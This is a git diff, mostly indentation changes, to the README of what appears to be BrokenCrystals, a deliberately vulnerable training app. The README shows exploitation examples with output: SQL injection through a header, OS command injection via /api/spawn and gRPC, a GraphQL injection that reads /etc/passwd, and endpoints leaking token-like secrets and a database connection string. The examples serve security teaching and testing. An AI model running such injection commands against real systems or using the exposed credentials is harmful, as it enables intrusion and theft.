@@ -287,13 +287,16 @@ E2E_TARGET=http://localhost:3000 npm run test:e2e
   ```bash
   curl  -H "x-product-name: Opal'" https://qa.brokencrystals.com/api/products/views
   ```
+
   Response:
+
   ```json
   {
     "error": "UPDATE product SET views_count = views_count + 1 WHERE name = 'Opal'' - unterminated quoted string at or near \"'Opal''\"",
     "location": "/usr/src/app/dist/products/products.controller.js"
   }
   ```
+
   The location field in the JSON response reveals the full internal file path: /usr/src/app/dist/products/products.controller.js. This is sensitive information that should not be exposed to users, as it provides insights into the server's directory structure.
 
   </details>
@@ -464,19 +467,19 @@ E2E_TARGET=http://localhost:3000 npm run test:e2e
     <details>
       <summary>Example exposed database connection string</summary>
 
-    ```bash
-    curl http://brokencrystals.com/api/config
-    ```
+  ```bash
+  curl http://brokencrystals.com/api/config
+  ```
 
-    The server responds with configuration details:
+  The server responds with configuration details:
 
-    ```json
-    {
-      "awsBucket": "https://neuralegion-open-bucket.s3.amazonaws.com",
-      "sql": "postgres://bc:bc@postgres:5432/bc",
-      "googlemaps": "AIzaSyD2wIxpYCuNI0Zjt8kChs2hLTS5abVQfRQ"
-    }
-    ```
+  ```json
+  {
+    "awsBucket": "https://neuralegion-open-bucket.s3.amazonaws.com",
+    "sql": "postgres://bc:bc@postgres:5432/bc",
+    "googlemaps": "AIzaSyD2wIxpYCuNI0Zjt8kChs2hLTS5abVQfRQ"
+  }
+  ```
 
     </details>
 
@@ -486,40 +489,40 @@ E2E_TARGET=http://localhost:3000 npm run test:e2e
     <details>
       <summary>Example Exploitation</summary>
 
-    To demonstrate an OS Command Injection attack, you can use the following `curl` command:
+  To demonstrate an OS Command Injection attack, you can use the following `curl` command:
 
-    ```bash
-    $ curl 'https://brokencrystals.com/api/spawn?command=uname%20-a'
-    ```
+  ```bash
+  $ curl 'https://brokencrystals.com/api/spawn?command=uname%20-a'
+  ```
 
-    The response includes a result of code execution:
+  The response includes a result of code execution:
 
-    ```
-    Linux brokencrystals-5b9b6759cb-66vvt 6.1.115-126.197.amzn2023.x86_64 #1 SMP PREEMPT_DYNAMIC Tue Nov  5 17:36:57 UTC 2024 x86_64 Linux
-    ```
+  ```
+  Linux brokencrystals-5b9b6759cb-66vvt 6.1.115-126.197.amzn2023.x86_64 #1 SMP PREEMPT_DYNAMIC Tue Nov  5 17:36:57 UTC 2024 x86_64 Linux
+  ```
 
-    To demonstrate the attack via gRPC:
+  To demonstrate the attack via gRPC:
 
-    ```bash
-    grpcurl -plaintext -proto src/grpc/os.proto -d '{"command": "id"}' localhost:5000 os.OsService/RunCommand
-    ```
+  ```bash
+  grpcurl -plaintext -proto src/grpc/os.proto -d '{"command": "id"}' localhost:5000 os.OsService/RunCommand
+  ```
 
     </details>
 
     <details>
       <summary>Another Example Exploitation on graphQL</summary>
 
-    To demonstrate another SSTI attack, you can use the following `curl` command:
+  To demonstrate another SSTI attack, you can use the following `curl` command:
 
-    ```bash
-    curl -i -X POST -H Content-Type:application/json -H Accept:application/json 'https://brokencrystals.com/graphql' -d '{"query":"query ($getCommandResult_command: String!) { getCommandResult (command: $getCommandResult_command) }" ,"variables":{"getCommandResult_command":"/bin/cat /etc/passwd "}}'
-    ```
+  ```bash
+  curl -i -X POST -H Content-Type:application/json -H Accept:application/json 'https://brokencrystals.com/graphql' -d '{"query":"query ($getCommandResult_command: String!) { getCommandResult (command: $getCommandResult_command) }" ,"variables":{"getCommandResult_command":"/bin/cat /etc/passwd "}}'
+  ```
 
-    The response includes a result of code execution:
+  The response includes a result of code execution:
 
-    ```
-    {"data":{"getCommandResult":"root:x:0:0:root:/root:/bin/sh\nbin:x:1:1:bin:/bin:/sbin/nologin\ndaemon:x:2:2:daemon:/sbin:/sbin/nologin\nlp:x:4:7:lp:/var/spool/lpd:/sbin/nologin\nsync:x:5:0:sync:/sbin:/bin/sync\nshutdown:x:6:0:shutdown:/sbin:/sbin/shutdown\nhalt:x:7:0:halt:/sbin:/sbin/halt\nmail:x:8:12:mail:/var/mail:/sbin/nologin\nnews:x:9:13:news:/usr/lib/news:/sbin/nologin\nuucp:x:10:14:uucp:/var/spool/uucppublic:/sbin/nologin\ncron:x:16:16:cron:/var/spool/cron:/sbin/nologin\nftp:x:21:21::/var/lib/ftp:/sbin/nologin\nsshd:x:22:22:sshd:/dev/null:/sbin/nologin\ngames:x:35:35:games:/usr/games:/sbin/nologin\nntp:x:123:123:NTP:/var/empty:/sbin/nologin\nguest:x:405:100:guest:/dev/null:/sbin/nologin\nnobody:x:65534:65534:nobody:/:/sbin/nologin\nnode:x:1000:1000::/home/node:/bin/sh\n"}}%
-    ```
+  ```
+  {"data":{"getCommandResult":"root:x:0:0:root:/root:/bin/sh\nbin:x:1:1:bin:/bin:/sbin/nologin\ndaemon:x:2:2:daemon:/sbin:/sbin/nologin\nlp:x:4:7:lp:/var/spool/lpd:/sbin/nologin\nsync:x:5:0:sync:/sbin:/bin/sync\nshutdown:x:6:0:shutdown:/sbin:/sbin/shutdown\nhalt:x:7:0:halt:/sbin:/sbin/halt\nmail:x:8:12:mail:/var/mail:/sbin/nologin\nnews:x:9:13:news:/usr/lib/news:/sbin/nologin\nuucp:x:10:14:uucp:/var/spool/uucppublic:/sbin/nologin\ncron:x:16:16:cron:/var/spool/cron:/sbin/nologin\nftp:x:21:21::/var/lib/ftp:/sbin/nologin\nsshd:x:22:22:sshd:/dev/null:/sbin/nologin\ngames:x:35:35:games:/usr/games:/sbin/nologin\nntp:x:123:123:NTP:/var/empty:/sbin/nologin\nguest:x:405:100:guest:/dev/null:/sbin/nologin\nnobody:x:65534:65534:nobody:/:/sbin/nologin\nnode:x:1000:1000::/home/node:/bin/sh\n"}}%
+  ```
 
     </details>
 
@@ -527,44 +530,44 @@ E2E_TARGET=http://localhost:3000 npm run test:e2e
     <details>
       <summary>Example Exploitation of Secret Tokens</summary>
 
-    To demonstrate the exposure of secret tokens, you can use the following `curl` commands:
+  To demonstrate the exposure of secret tokens, you can use the following `curl` commands:
 
-    ```bash
-    curl https://brokencrystals.com/api/secrets
-    ```
+  ```bash
+  curl https://brokencrystals.com/api/secrets
+  ```
 
-    Response:
+  Response:
 
-    ```json
-    {
-      "codeclimate": "CODECLIMATE_REPO_TOKEN=62864c476ade6ab9d10d0ce0901ae2c211924852a28c5f960ae5165c1fdfec73",
-      "facebook": "EAACEdEose0cBAHyDF5HI5o2auPWv3lPP3zNYuWWpjMrSaIhtSvX73lsLOcas5k8GhC5HgOXnbF3rXRTczOpsbNb54CQL8LcQEMhZAWAJzI0AzmL23hZByFAia5avB6Q4Xv4u2QVoAdH0mcJhYTFRpyJKIAyDKUEBzz0GgZDZD",
-      "google_b64": "QUl6YVN5RGFHbVdLYTRKc1haLUhqR3c3SVNMbl8zbmFtQkdld1Fl",
-      "google_oauth": "188968487735-c7hh7k87juef6vv84697sinju2bet7gn.apps.googleusercontent.com",
-      "google_oauth_token": "ya29.a0TgU6SMDItdQQ9J7j3FVgJuByTTevl0FThTEkBs4pA4-9tFREyf2cfcL-_JU6Trg1O0NWwQKie4uGTrs35kmKlxohWgcAl8cg9DTxRx-UXFS-S1VYPLVtQLGYyNTfGp054Ad3ej73-FIHz3RZY43lcKSorbZEY4BI",
-      "heroku": "herokudev.staging.endosome.975138 pid=48751 request_id=0e9a8698-a4d2-4925-a1a5-113234af5f60",
-      "hockey_app": "HockeySDK: 203d3af93f4a218bfb528de08ae5d30ff65e1cf",
-      "outlook": "https://outlook.office.com/webhook/7dd49fc6-1975-443d-806c-08ebe8f81146@a532313f-11ec-43a2-9a7a-d2e27f4f3478/IncomingWebhook/8436f62b50ab41b3b93ba1c0a50a0b88/eff4cd58-1bb8-4899-94de-795f656b4a18",
-      "paypal": "access_token$production$x0lb4r69dvmmnufd$3ea7cb281754b7da7dac131ef5783321",
-      "slack": "xoxo-175588824543-175748345725-176608801663-826315f84e553d482bb7e73e8322sdf3"
-    }
-    ```
+  ```json
+  {
+    "codeclimate": "CODECLIMATE_REPO_TOKEN=62864c476ade6ab9d10d0ce0901ae2c211924852a28c5f960ae5165c1fdfec73",
+    "facebook": "EAACEdEose0cBAHyDF5HI5o2auPWv3lPP3zNYuWWpjMrSaIhtSvX73lsLOcas5k8GhC5HgOXnbF3rXRTczOpsbNb54CQL8LcQEMhZAWAJzI0AzmL23hZByFAia5avB6Q4Xv4u2QVoAdH0mcJhYTFRpyJKIAyDKUEBzz0GgZDZD",
+    "google_b64": "QUl6YVN5RGFHbVdLYTRKc1haLUhqR3c3SVNMbl8zbmFtQkdld1Fl",
+    "google_oauth": "188968487735-c7hh7k87juef6vv84697sinju2bet7gn.apps.googleusercontent.com",
+    "google_oauth_token": "ya29.a0TgU6SMDItdQQ9J7j3FVgJuByTTevl0FThTEkBs4pA4-9tFREyf2cfcL-_JU6Trg1O0NWwQKie4uGTrs35kmKlxohWgcAl8cg9DTxRx-UXFS-S1VYPLVtQLGYyNTfGp054Ad3ej73-FIHz3RZY43lcKSorbZEY4BI",
+    "heroku": "herokudev.staging.endosome.975138 pid=48751 request_id=0e9a8698-a4d2-4925-a1a5-113234af5f60",
+    "hockey_app": "HockeySDK: 203d3af93f4a218bfb528de08ae5d30ff65e1cf",
+    "outlook": "https://outlook.office.com/webhook/7dd49fc6-1975-443d-806c-08ebe8f81146@a532313f-11ec-43a2-9a7a-d2e27f4f3478/IncomingWebhook/8436f62b50ab41b3b93ba1c0a50a0b88/eff4cd58-1bb8-4899-94de-795f656b4a18",
+    "paypal": "access_token$production$x0lb4r69dvmmnufd$3ea7cb281754b7da7dac131ef5783321",
+    "slack": "xoxo-175588824543-175748345725-176608801663-826315f84e553d482bb7e73e8322sdf3"
+  }
+  ```
 
-    ```bash
-    curl https://brokencrystals.com/api/config
-    ```
+  ```bash
+  curl https://brokencrystals.com/api/config
+  ```
 
-    Response:
+  Response:
 
-    ```json
-    {
-      "awsBucket": "https://neuralegion-open-bucket.s3.amazonaws.com",
-      "sql": "postgres://bc:bc@postgres:5432/bc",
-      "googlemaps": "AIzaSyD2wIxpYCuNI0Zjt8kChs2hLTS5abVQfRQ"
-    }
-    ```
+  ```json
+  {
+    "awsBucket": "https://neuralegion-open-bucket.s3.amazonaws.com",
+    "sql": "postgres://bc:bc@postgres:5432/bc",
+    "googlemaps": "AIzaSyD2wIxpYCuNI0Zjt8kChs2hLTS5abVQfRQ"
+  }
+  ```
 
-    These responses reveal sensitive information, such as API keys, database connection strings, and other tokens, which should not be publicly accessible.
+  These responses reveal sensitive information, such as API keys, database connection strings, and other tokens, which should not be publicly accessible.
 
     </details>
 
@@ -867,6 +870,7 @@ E2E_TARGET=http://localhost:3000 npm run test:e2e
   ```
 
   #### Output:
+
   ```
   ↳ bootstrap 4.1.0 has known vulnerabilities:
     - severity: medium; summary: XSS in collapse data-parent attribute; CVE: CVE-2018-14040; https://github.com/twbs/bootstrap/issues/20184
